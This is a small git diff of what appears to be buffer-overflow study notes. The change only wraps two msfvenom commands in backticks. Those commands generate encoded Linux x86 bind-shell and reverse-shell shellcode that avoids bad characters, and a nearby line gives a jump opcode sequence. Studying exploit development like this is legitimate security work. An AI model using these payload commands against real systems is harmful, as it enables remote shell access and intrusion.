@@ -45,10 +45,10 @@ Hence need \x83\xc0\x0c\xff\xe0 in payload to jump 12 characters.
 ![image](https://user-images.githubusercontent.com/55306768/70130148-9d767f80-16b2-11ea-84ad-ce83e0c95552.png)
 
 * To get a shell payload for x86 local Linux target and avoid bad characters.
-msfvenom -p linux/x86/shell_bind_tcp LPORT=4444 -f c –b "\x00\x0a\x0d\x20" –e x86/shikata_ga_nai
+`msfvenom -p linux/x86/shell_bind_tcp LPORT=4444 -f c –b "\x00\x0a\x0d\x20" –e x86/shikata_ga_nai`
 
 * For remote victim IP can use reverse shell payload
-msfvenom -p linux/x86/shell_reverse_tcp tcp LPORT=4444 -f c –b "\x00\x0a\x0d\x20" –e x86/shikata_ga_nai
+`msfvenom -p linux/x86/shell_reverse_tcp tcp LPORT=4444 -f c –b "\x00\x0a\x0d\x20" –e x86/shikata_ga_nai`
 
 ![image](https://user-images.githubusercontent.com/55306768/70213836-e68b0a00-176c-11ea-9924-3064dc4bc5a0.png)
 
